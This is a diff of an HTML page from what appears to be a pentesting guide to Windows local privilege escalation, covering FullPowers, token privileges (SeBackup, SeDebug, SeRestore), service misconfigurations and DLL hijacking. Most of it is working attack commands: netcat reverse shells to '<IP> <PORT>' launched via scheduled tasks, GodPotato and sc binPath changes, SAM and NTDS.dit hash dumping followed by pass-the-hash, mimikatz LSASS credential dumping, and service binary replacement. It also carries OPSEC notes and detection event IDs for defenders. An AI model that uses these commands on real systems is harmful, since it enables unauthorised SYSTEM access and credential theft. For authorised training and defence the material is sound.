+.\FullPowers.exe -c &quot;C:\Users\Public\nc64.exe &lt;IP&gt; &lt;PORT&gt; -e cmd&quot; -z</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> <code>-c</code> is the command to run with the new token (the default is <code>cmd.exe</code>), <code>-z</code> creates the process and exits without interacting, <code>-x</code> tries to get a wider set of privileges (it may fail as <code>NETWORK SERVICE</code>), and <code>-v</code> is for debugging. The privileges come back <strong>only in the new process</strong>. The old shell stays filtered, so continue from the new one.</p>
+<h5>3) The same idea by hand, without FullPowers</h5>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>$privs = &quot;SeAssignPrimaryTokenPrivilege&quot;,&quot;SeIncreaseQuotaPrivilege&quot;,&quot;SeImpersonatePrivilege&quot;,&quot;SeChangeNotifyPrivilege&quot;,&quot;SeCreateGlobalPrivilege&quot;
+<span class="c"># <bdi dir="ltr">if you are NETWORK SERVICE: set UserId to &quot;NT AUTHORITY\NETWORKSERVICE&quot;</bdi></span>
+$principal = New-ScheduledTaskPrincipal -UserId &quot;LOCALSERVICE&quot; -LogonType ServiceAccount -RequiredPrivilege $privs
+$action = New-ScheduledTaskAction -Execute &quot;C:\Users\Public\nc64.exe&quot; -Argument &quot;&lt;IP&gt; &lt;PORT&gt; -e cmd&quot;
+
+Register-ScheduledTask -TaskName &quot;&lt;TASK_NAME&gt;&quot; -Action $action -Principal $principal
+Start-ScheduledTask -TaskName &quot;&lt;TASK_NAME&gt;&quot;
+
+<span class="c"># <bdi dir="ltr">once the shell arrives</bdi></span>
+Unregister-ScheduledTask -TaskName &quot;&lt;TASK_NAME&gt;&quot; -Confirm:$false</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The important part is <code>-RequiredPrivilege</code>. Without it you get back privileges such as SeAssignPrimaryToken, but not SeImpersonate.</p>
+<h5>4) Check, then continue to SYSTEM</h5>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">in the new shell</bdi></span>
+whoami /priv             <span class="c"> # <bdi dir="ltr">SeImpersonatePrivilege is listed now</bdi></span>
+.\GodPotato-NET4.exe -cmd &quot;cmd /c whoami&quot;
+.\GodPotato-NET4.exe -cmd &quot;C:\Users\Public\nc64.exe &lt;IP&gt; &lt;PORT2&gt; -e cmd&quot;</code></pre></div>
+<p>From here you are in the normal SeImpersonate scenario: choose the Potato that fits the Windows version from the table above.</p>
+<p class="k k-warn"><strong>Limits of this scenario:</strong> FullPowers is made for <code>LOCAL SERVICE</code> and <code>NETWORK SERVICE</code> only. It does not help an ordinary user, because the task returns what the account is already entitled to and adds nothing to it. If the tool fails, first check whether the account can register a task at all.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> if you do it by hand and delete the task, and <span class="sig high" role="img" aria-label="Loud"></span> if you drop FullPowers and a Potato on disk, because they are well-known tools. Creating the task is logged as <strong>4698</strong> and deleting it as <strong>4699</strong> (if auditing of Other Object Access Events is on), plus <strong>106</strong> and <strong>141</strong> in <code>Microsoft-Windows-TaskScheduler/Operational</code>. For the blue team: a service account registering a task for itself, followed by a process running as SYSTEM, deserves an alert.</p>
+<blockquote>
+<p class="k k-lab"><strong>Worked example:</strong> a flaw in the UPnP Device Host service (<code>upnphost</code>) gave us a shell as <code>nt authority\local service</code> → <code>whoami /priv</code> has only <code>SeChangeNotifyPrivilege</code> and <code>SeCreateGlobalPrivilege</code> → <code>FullPowers.exe -c &quot;C:\Users\Public\nc64.exe &lt;IP&gt; &lt;PORT&gt; -e cmd&quot; -z</code> → a new shell with <code>SeImpersonatePrivilege  Enabled</code> → <code>GodPotato-NET4.exe -cmd &quot;cmd /c whoami&quot;</code> → <code>nt authority\system</code>.</p>
+</blockquote>
+<p class="k k-ref"><strong>Sources:</strong> <a href="https://github.com/itm4n/FullPowers">FullPowers (itm4n)</a>, <a href="https://itm4n.github.io/localservice-privileges/">Give Me Back My Privileges! Please? (itm4n)</a>, <a href="https://hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/privilege-escalation-abusing-tokens.html">HackTricks – Abusing Tokens</a></p>
+<h3 id="Windows-Local-PrivEsc-s70">SeBackupPrivilege <a class="anchor" href="#Windows-Local-PrivEsc-s70" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>reg save hklm\sam C:\Users\Public\SAM.hive
 reg save hklm\system C:\Users\Public\SYSTEM.hive</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> This privilege lets you read any file (for backup purposes). <code>reg save</code> saves SAM (the local users&#39; hashes) and SYSTEM (the <strong>boot key</strong> that decrypts SAM). Copy them to your machine and extract the hashes:</p>
@@ -786,7 +841,7 @@ reg save hklm\system C:\Users\Public\SYSTEM.hive</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> It extracts the NTLM hashes of every local user. Then <strong>Pass-the-Hash</strong> with the Administrator&#39;s hash:</p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>impacket-psexec Administrator@&lt;IP&gt; -hashes :&lt;NTHASH&gt;
 evil-winrm -i &lt;IP&gt; -u Administrator -H &lt;NTHASH&gt;</code></pre></div>
-<h4 id="Windows-Local-PrivEsc-s70">On a Domain Controller (NTDS.dit) <a class="anchor" href="#Windows-Local-PrivEsc-s70" aria-label="Link to this section">#</a></h4>
+<h4 id="Windows-Local-PrivEsc-s71">On a Domain Controller (NTDS.dit) <a class="anchor" href="#Windows-Local-PrivEsc-s71" aria-label="Link to this section">#</a></h4>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/giuliano108/SeBackupPrivilege"><svg aria-hidden="true"><use href="#i-git"/></svg>giuliano108/SeBackupPrivilege</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">a shadow copy, because ntds.dit is locked while running</bdi></span>
 <span class="c"># <bdi dir="ltr">the script.txt file:</bdi></span>
@@ -799,7 +854,7 @@ robocopy /b z:\Windows\NTDS C:\Users\Public ntds.dit
 reg save hklm\system C:\Users\Public\SYSTEM.hive</code></pre></div>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>impacket-secretsdump -ntds ntds.dit -system SYSTEM.hive LOCAL</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> On the DC, the hashes of <strong>every domain user</strong> are in <code>ntds.dit</code>. The file is locked while running, so you create a <strong>Shadow Copy</strong> with <code>diskshadow</code> and copy it with <code>robocopy /b</code> (<code>/b</code> = backup mode, which uses SeBackupPrivilege and bypasses the ACL). The <code>SeBackupPrivilege</code> tool provides cmdlets that do the same (<code>Copy-FileSeBackupPrivilege</code>).</p>
-<h3 id="Windows-Local-PrivEsc-s71">SeRestorePrivilege / SeTakeOwnershipPrivilege <a class="anchor" href="#Windows-Local-PrivEsc-s71" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s72">SeRestorePrivilege / SeTakeOwnershipPrivilege <a class="anchor" href="#Windows-Local-PrivEsc-s72" aria-label="Link to this section">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/xct/SeRestoreAbuse"><svg aria-hidden="true"><use href="#i-git"/></svg>xct/SeRestoreAbuse</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">SeTakeOwnership: make yourself the owner and give yourself Full Control</bdi></span>
 takeown /f &quot;C:\Program Files\VulnApp\service.exe&quot;
@@ -812,11 +867,11 @@ icacls &quot;C:\Program Files\VulnApp\service.exe&quot; /grant &quot;%USERNAME%&
 <li><strong>SeTakeOwnership</strong>: you can take ownership of any file, and the owner can always change the ACL → you give yourself Full Control and replace a binary that runs as SYSTEM.</li>
 <li><strong>SeRestore</strong>: write to any file or registry key. <code>SeRestoreAbuse</code> changes a service&#39;s ImagePath (seclogon) in the registry and starts it.</li>
 </ul>
-<h3 id="Windows-Local-PrivEsc-s72">SeDebugPrivilege <a class="anchor" href="#Windows-Local-PrivEsc-s72" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s73">SeDebugPrivilege <a class="anchor" href="#Windows-Local-PrivEsc-s73" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>mimikatz # privilege::debug
 mimikatz # sekurlsa::logonpasswords</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> It lets you open the memory of any process, even SYSTEM&#39;s. So you can read <strong>LSASS</strong> and pull credentials, or inject into a process running as SYSTEM (such as <code>winlogon.exe</code>) and take its token.</p>
-<h3 id="Windows-Local-PrivEsc-s73">SeManageVolumePrivilege <a class="anchor" href="#Windows-Local-PrivEsc-s73" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s74">SeManageVolumePrivilege <a class="anchor" href="#Windows-Local-PrivEsc-s74" aria-label="Link to this section">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/CsEnox/SeManageVolumeExploit"><svg aria-hidden="true"><use href="#i-git"/></svg>CsEnox/SeManageVolumeExploit</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>.\SeManageVolumeExploit.exe         <span class="c"> # <bdi dir="ltr">gives BUILTIN\Users write access to C:\</bdi></span>
 icacls C:\Windows\System32          <span class="c"> # <bdi dir="ltr">verify</bdi></span></code></pre></div>
@@ -824,8 +879,8 @@ icacls C:\Windows\System32          <span class="c"> # <bdi dir="ltr">verify</bd
 <blockquote>
 <p class="k k-lab"><strong>Worked example:</strong> RCE in a web app on IIS → <code>whoami /priv</code> → <code>SeImpersonatePrivilege  Enabled</code> → <code>GodPotato.exe -cmd &quot;cmd /c whoami&quot;</code> → <code>nt authority\system</code>, or <code>PrintSpoofer64.exe -i -c cmd</code> if the Spooler is running. On MSSQL: <code>xp_cmdshell &#39;whoami /priv&#39;</code> → the same story with the service account.</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s74"><span class="num">7.</span> Services Exploitation <a class="anchor" href="#Windows-Local-PrivEsc-s74" aria-label="Link to this section">#</a></h2>
-<h3 id="Windows-Local-PrivEsc-s75">Enumeration <a class="anchor" href="#Windows-Local-PrivEsc-s75" aria-label="Link to this section">#</a></h3>
+<h2 id="Windows-Local-PrivEsc-s75"><span class="num">7.</span> Services Exploitation <a class="anchor" href="#Windows-Local-PrivEsc-s75" aria-label="Link to this section">#</a></h2>
+<h3 id="Windows-Local-PrivEsc-s76">Enumeration <a class="anchor" href="#Windows-Local-PrivEsc-s76" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Get-Service
 Get-Service | Select-Object DisplayName,Status,ServiceName,Can*
 Get-CimInstance -ClassName win32_service | Select Name,State,StartMode,StartName,PathName | Where-Object {$_.State -like 'Running'}
@@ -839,7 +894,7 @@ ConvertFrom-SddlString -Sddl &quot;&lt;SDDL&gt;&quot; -Type ServiceRights  <span
 <li><strong><code>PathName</code></strong>: the path of the binary (spaces without quotes? is the file itself writable?).</li>
 <li><strong>The permissions (SDDL)</strong>: can you change its settings? Can you start / stop it?</li>
 </ol>
-<h3 id="Windows-Local-PrivEsc-s76">Understanding service SDDL <a class="anchor" href="#Windows-Local-PrivEsc-s76" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s77">Understanding service SDDL <a class="anchor" href="#Windows-Local-PrivEsc-s77" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>D:(A;;CCLCSWRPWPDTLOCRRC;;;SY)(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;BA)(A;;CCLCSWLOCRRC;;;IU)(A;;RPWPDC;;;AU)</code></pre></div>
 <div class="table" tabindex="0"><table><thead><tr>
 <th>Part</th>
@@ -875,7 +930,7 @@ ConvertFrom-SddlString -Sddl &quot;&lt;SDDL&gt;&quot; -Type ServiceRights  <span
 </tr>
 </tbody></table></div>
 <p class="k k-target">In this example, the last ACE is <code>(A;;RPWPDC;;;AU)</code> → <strong>any logged-in user</strong> can start, stop and <strong>change the settings</strong> = SYSTEM.</p>
-<h3 id="Windows-Local-PrivEsc-s77">7.1 Weak Service Permissions (changing the binPath) <a class="anchor" href="#Windows-Local-PrivEsc-s77" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s78">7.1 Weak Service Permissions (changing the binPath) <a class="anchor" href="#Windows-Local-PrivEsc-s78" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>sc.exe config &lt;SERVICE&gt; binPath= &quot;C:\Users\Public\nc64.exe &lt;IP&gt; &lt;PORT&gt; -e cmd.exe&quot;
 sc.exe config &lt;SERVICE&gt; obj= LocalSystem         <span class="c"> # <bdi dir="ltr">if it does not run as SYSTEM</bdi></span>
 sc.exe stop &lt;SERVICE&gt;
@@ -883,14 +938,14 @@ sc.exe start &lt;SERVICE&gt;</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> If you have <code>SERVICE_CHANGE_CONFIG</code> (DC), you change the binary path to any command you want, and as soon as the service starts it runs as SYSTEM. ⚠️ There must be a space after <code>binPath=</code>. The service will fail to start (nc is not a real service), but the command will already have run. For a stable shell, use a payload that creates a new process, or <code>cmd /c net localgroup administrators &lt;user&gt; /add</code>.</p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>sc.exe sdset &lt;SERVICE&gt; &quot;&lt;NEW_SDDL&gt;&quot;</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> If you have <code>WD</code> (WRITE_DAC) on the service, you can write a new SDDL that gives you every right.</p>
-<h3 id="Windows-Local-PrivEsc-s78">7.2 Weak Service Binary Permissions <a class="anchor" href="#Windows-Local-PrivEsc-s78" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s79">7.2 Weak Service Binary Permissions <a class="anchor" href="#Windows-Local-PrivEsc-s79" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>icacls &quot;C:\Program Files\VulnApp\service.exe&quot;
 <span class="c"># <bdi dir="ltr">if BUILTIN\Users:(F) or (M):</bdi></span>
 move &quot;C:\Program Files\VulnApp\service.exe&quot; &quot;C:\Program Files\VulnApp\service.exe.bak&quot;
 copy C:\Users\Public\evil.exe &quot;C:\Program Files\VulnApp\service.exe&quot;
 sc.exe stop VulnSvc; sc.exe start VulnSvc        <span class="c"> # <bdi dir="ltr">or wait for a restart</bdi></span></code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> If you can write to the exe itself, replace it with a payload. If you cannot restart the service but it is <code>AUTO_START</code>, you may be able to restart the machine (<code>shutdown /r /t 0</code>) if you have <code>SeShutdownPrivilege</code>.</p>
-<h3 id="Windows-Local-PrivEsc-s79">7.3 Unquoted Service Path <a class="anchor" href="#Windows-Local-PrivEsc-s79" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s80">7.3 Unquoted Service Path <a class="anchor" href="#Windows-Local-PrivEsc-s80" aria-label="Link to this section">#</a></h3>
 <figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart LR
     P[&quot;C:\Program Files\My App\Service Folder\svc.exe&lt;br/&gt;(no quotes)&quot;] --&gt; T1[&quot;1. C:\Program.exe&quot;]
     T1 --&gt; T2[&quot;2. C:\Program Files\My.exe&quot;]
@@ -905,31 +960,31 @@ wmic service get name,pathname,startmode | findstr /i /v &quot;C:\Windows\\&quot
 icacls &quot;C:\Program Files\My App&quot;</code></pre></div>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>copy C:\Users\Public\evil.exe &quot;C:\Program Files\My App\Service.exe&quot;
 sc.exe stop &lt;SERVICE&gt;; sc.exe start &lt;SERVICE&gt;</code></pre></div>
-<h3 id="Windows-Local-PrivEsc-s80">7.4 Weak Service Registry Permissions <a class="anchor" href="#Windows-Local-PrivEsc-s80" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s81">7.4 Weak Service Registry Permissions <a class="anchor" href="#Windows-Local-PrivEsc-s81" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Get-Acl HKLM:\SYSTEM\CurrentControlSet\Services\&lt;SERVICE&gt; | Format-List
 Set-ItemProperty -Path &quot;HKLM:\SYSTEM\CurrentControlSet\Services\&lt;SERVICE&gt;&quot; -Name ImagePath -Value &quot;C:\Users\Public\evil.exe&quot;
 Get-ItemProperty -Path &quot;HKLM:\SYSTEM\CurrentControlSet\Services\&lt;SERVICE&gt;&quot;</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> Each service&#39;s settings are stored in <code>HKLM\SYSTEM\CurrentControlSet\Services\&lt;name&gt;</code>. If you cannot change the service with <code>sc</code> but its registry key is writable (<code>FullControl</code> or <code>SetValue</code> for Users), change <code>ImagePath</code> directly: the same result as <code>sc config binPath</code>.</p>
-<h3 id="Windows-Local-PrivEsc-s81">7.5 Registry AppendData / CreateSubKey (Perfusion) <a class="anchor" href="#Windows-Local-PrivEsc-s81" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s82">7.5 Registry AppendData / CreateSubKey (Perfusion) <a class="anchor" href="#Windows-Local-PrivEsc-s82" aria-label="Link to this section">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/itm4n/Perfusion"><svg aria-hidden="true"><use href="#i-git"/></svg>itm4n/Perfusion</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>.\Perfusion.exe -c cmd -i</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> Even if you cannot change the values of the service key, if you can <strong>create a new subkey</strong> inside it (CreateSubKey / AppendData), as with the <code>RpcEptMapper</code> and <code>Dnscache</code> services on <strong>Windows 7 / Server 2008 R2</strong>, you can create a key named <code>Performance</code> and specify a DLL in it. When anyone requests performance counters (WMI), your DLL is loaded into a process running as SYSTEM. Perfusion does this automatically.</p>
-<h3 id="Windows-Local-PrivEsc-s82">7.6 Recovery Actions <a class="anchor" href="#Windows-Local-PrivEsc-s82" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s83">7.6 Recovery Actions <a class="anchor" href="#Windows-Local-PrivEsc-s83" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>sc.exe qfailure &lt;SERVICE&gt;</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> Services can have a command that runs <strong>when they crash</strong> (Run a program). If the specified program is writable, or you can change the recovery action, and you can crash the service → your code runs with its privileges.</p>
-<h3 id="Windows-Local-PrivEsc-s83">7.7 A disabled service <a class="anchor" href="#Windows-Local-PrivEsc-s83" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s84">7.7 A disabled service <a class="anchor" href="#Windows-Local-PrivEsc-s84" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>sc.exe config &lt;SERVICE&gt; start= demand     <span class="c"> # <bdi dir="ltr">if you have the right to change settings</bdi></span>
 sc.exe config &lt;SERVICE&gt; depend= &quot;&quot;        <span class="c"> # <bdi dir="ltr">if it depends on a disabled service</bdi></span></code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> Sometimes you find a weak service that is <code>START_TYPE = DISABLED</code>. If you have <code>DC</code> (change config), you can set it to <code>demand</code> (manual) and start it.</p>
-<h3 id="Windows-Local-PrivEsc-s84">Managing services <a class="anchor" href="#Windows-Local-PrivEsc-s84" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s85">Managing services <a class="anchor" href="#Windows-Local-PrivEsc-s85" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>sc.exe create SimpleService binPath= &quot;C:\Users\Public\simpleService.exe&quot;  <span class="c"> # <bdi dir="ltr">create (needs admin)</bdi></span>
 sc.exe delete SimpleService                                               <span class="c"> # <bdi dir="ltr">delete</bdi></span>
 Restart-Service -Name SimpleService</code></pre></div>
-<h3 id="Windows-Local-PrivEsc-s85">DLLs loaded by a service <a class="anchor" href="#Windows-Local-PrivEsc-s85" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s86">DLLs loaded by a service <a class="anchor" href="#Windows-Local-PrivEsc-s86" aria-label="Link to this section">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://learn.microsoft.com/en-us/sysinternals/downloads/listdlls">Microsoft Sysinternals ListDLLs</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>.\Listdlls64.exe /accepteula simpleService</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> It shows the DLLs the process has loaded, which is useful for finding a DLL loaded from a folder you can write to (section 9).</p>
-<h2 id="Windows-Local-PrivEsc-s86"><span class="num">8.</span> Programs &amp; Processes <a class="anchor" href="#Windows-Local-PrivEsc-s86" aria-label="Link to this section">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s87"><span class="num">8.</span> Programs &amp; Processes <a class="anchor" href="#Windows-Local-PrivEsc-s87" aria-label="Link to this section">#</a></h2>
 <figure><img src="../images/diag-lpe-programs.png" alt="Programs and processes" width="1500" height="297" loading="lazy" decoding="async"><figcaption>Look for: <strong>installed programs</strong> with a version that has a CVE or writable folders → <strong>processes running as SYSTEM</strong> whose files are writable → <strong>ports on 127.0.0.1</strong> (internal admin panels) → <strong>command lines</strong> containing passwords.</figcaption></figure>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Get-Process
 Get-CimInstance win32_process | select ProcessId,Name,ExecutablePath,CommandLine
@@ -947,19 +1002,19 @@ Get-ChildItem &quot;C:\Program Files&quot;, &quot;C:\Program Files (x86)&quot;</
 <li><strong>Old versions</strong> of programs with a known CVE (search by DisplayVersion).</li>
 <li><code>CommandLine</code> sometimes contains passwords passed as arguments.</li>
 </ul>
-<h3 id="Windows-Local-PrivEsc-s87">Writable program folders <a class="anchor" href="#Windows-Local-PrivEsc-s87" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s88">Writable program folders <a class="anchor" href="#Windows-Local-PrivEsc-s88" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>.\accesschk.exe /accepteula -uwdqs Users &quot;C:\Program Files&quot;
 .\accesschk.exe /accepteula -uwdqs &quot;Authenticated Users&quot; &quot;C:\Program Files (x86)&quot;
 Get-ChildItem &quot;C:\Program Files&quot;,&quot;C:\Program Files (x86)&quot; -Directory | %{ $a = icacls $_.FullName; if ($a -match &quot;(Everyone|Users|Authenticated Users):\(.*(F|M|W)&quot;) { $_.FullName } }</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> If the folder of a program that runs as SYSTEM (a service) or that an admin runs is writable, you can replace the exe or place a DLL next to it (DLL Hijacking – section 9).</p>
-<h3 id="Windows-Local-PrivEsc-s88">GUI programs running as SYSTEM (Insecure GUI Apps) <a class="anchor" href="#Windows-Local-PrivEsc-s88" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s89">GUI programs running as SYSTEM (Insecure GUI Apps) <a class="anchor" href="#Windows-Local-PrivEsc-s89" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>tasklist /v /fi &quot;username eq system&quot; | findstr /v /i &quot;svchost csrss winlogon services lsass smss&quot;</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> If a program with a GUI runs as SYSTEM and you can interact with it (RDP / console), look for any <strong>File → Open / Save As</strong> window: type <code>C:\Windows\System32\cmd.exe</code> in the address bar and press Enter (or right-click → Open) → cmd opens as SYSTEM because it is a child of that process.</p>
-<h3 id="Windows-Local-PrivEsc-s89">Drivers <a class="anchor" href="#Windows-Local-PrivEsc-s89" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s90">Drivers <a class="anchor" href="#Windows-Local-PrivEsc-s90" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>driverquery /v /fo list
 Get-CimInstance Win32_PnPSignedDriver | select DeviceName,DriverVersion,Manufacturer | ?{ $_.Manufacturer -notmatch 'Microsoft' }</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> Third-party drivers may have known vulnerabilities (CVEs) that give you kernel code execution. Search for the driver&#39;s name and version.</p>
-<h3 id="Windows-Local-PrivEsc-s90">Windows Subsystem for Linux (WSL) <a class="anchor" href="#Windows-Local-PrivEsc-s90" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s91">Windows Subsystem for Linux (WSL) <a class="anchor" href="#Windows-Local-PrivEsc-s91" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>wsl --list --verbose
 wsl whoami
 wsl -u root id
@@ -969,10 +1024,10 @@ dir \\wsl$\</code></pre></div>
 <blockquote>
 <p class="k k-lab"><strong>Worked example:</strong> <code>netstat -ano | findstr LISTENING</code> → <code>127.0.0.1:8080</code> belongs to a process running as SYSTEM (the admin panel of a backup program) → port forward (<code>ssh -L 8080:127.0.0.1:8080</code> or chisel) → the default password works → it has a &quot;run script before backup&quot; option → a command as SYSTEM.</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s91"><span class="num">9.</span> DLL Hijacking <a class="anchor" href="#Windows-Local-PrivEsc-s91" aria-label="Link to this section">#</a></h2>
-<h3 id="Windows-Local-PrivEsc-s92">The idea <a class="anchor" href="#Windows-Local-PrivEsc-s92" aria-label="Link to this section">#</a></h3>
+<h2 id="Windows-Local-PrivEsc-s92"><span class="num">9.</span> DLL Hijacking <a class="anchor" href="#Windows-Local-PrivEsc-s92" aria-label="Link to this section">#</a></h2>
+<h3 id="Windows-Local-PrivEsc-s93">The idea <a class="anchor" href="#Windows-Local-PrivEsc-s93" aria-label="Link to this section">#</a></h3>
 <p>When a program loads a DLL <strong>without a full path</strong> (for example <code>LoadLibrary(&quot;helper.dll&quot;)</code>), Windows searches for it in folders in a specific order. If you can put a DLL with the same name in a folder that is <strong>searched before</strong> the real DLL&#39;s location (or the DLL does not exist at all), the program loads your DLL and your code runs <strong>with the program&#39;s privileges</strong>.</p>
-<h3 id="Windows-Local-PrivEsc-s93">Search order (SafeDllSearchMode enabled – the default) <a class="anchor" href="#Windows-Local-PrivEsc-s93" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s94">Search order (SafeDllSearchMode enabled – the default) <a class="anchor" href="#Windows-Local-PrivEsc-s94" aria-label="Link to this section">#</a></h3>
 <figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart TD
     A[&quot;1. The program's own folder (Application Directory)&quot;] --&gt; B[&quot;2. System Directory – C:\Windows\System32&quot;]
     B --&gt; C[&quot;3. 16-bit System Directory – C:\Windows\System&quot;]
@@ -987,7 +1042,7 @@ dir \\wsl$\</code></pre></div>
 <li><strong>The DLL does not exist (Phantom DLL):</strong> the program looks for a DLL that is not anywhere → the search reaches the PATH. If a PATH folder is writable (such as <code>C:\Python27\</code>) → put it there.</li>
 <li><strong>A writable folder inside System32</strong> (for example after SeManageVolume).</li>
 </ol>
-<h3 id="Windows-Local-PrivEsc-s94">How do you find a missing DLL? (Process Monitor) <a class="anchor" href="#Windows-Local-PrivEsc-s94" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s95">How do you find a missing DLL? (Process Monitor) <a class="anchor" href="#Windows-Local-PrivEsc-s95" aria-label="Link to this section">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://learn.microsoft.com/en-us/sysinternals/downloads/procmon">Microsoft Sysinternals Process Monitor</a></p>
 <p class="k k-note"><strong>Steps:</strong> run Procmon (on a test machine with the same program, because it needs admin) and set these filters:</p>
 <ul>
@@ -998,7 +1053,7 @@ dir \\wsl$\</code></pre></div>
 <p>Each line = a place where the program looked for a DLL and did not find it. If you can write to that place on the target machine → a vulnerability.</p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">does the PATH contain writable folders?</bdi></span>
 $env:Path -split ';' | %{ if ($_ -and (Test-Path $_)) { icacls $_ | Select-String &quot;Users|Everyone|Authenticated&quot; } }</code></pre></div>
-<h3 id="Windows-Local-PrivEsc-s95">Writing the DLL <a class="anchor" href="#Windows-Local-PrivEsc-s95" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s96">Writing the DLL <a class="anchor" href="#Windows-Local-PrivEsc-s96" aria-label="Link to this section">#</a></h3>
